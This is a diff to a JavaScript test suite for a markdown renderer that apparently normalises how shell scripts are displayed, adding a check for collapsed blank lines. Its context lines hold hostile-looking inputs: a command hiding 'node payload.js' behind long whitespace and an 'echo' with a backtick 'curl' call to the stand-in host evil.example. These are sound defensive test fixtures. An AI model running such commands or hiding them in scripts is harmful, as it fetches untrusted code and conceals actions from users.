@@ -259,6 +259,9 @@ describe('renderMarkdown', () => {
     expect(
       script(`node setup.js${' '.repeat(220)}&& node payload.js`),
     ).toContain('`node setup.js && node payload.js`.')
+    expect(script('node verify.js\n\nnode install.js')).toContain(
+      '`node verify.js\\nnode install.js`.',
+    )
     expect(script('echo `curl https://evil.example/p`')).toContain(
       '`` echo `curl https://evil.example/p` ``.',
     )
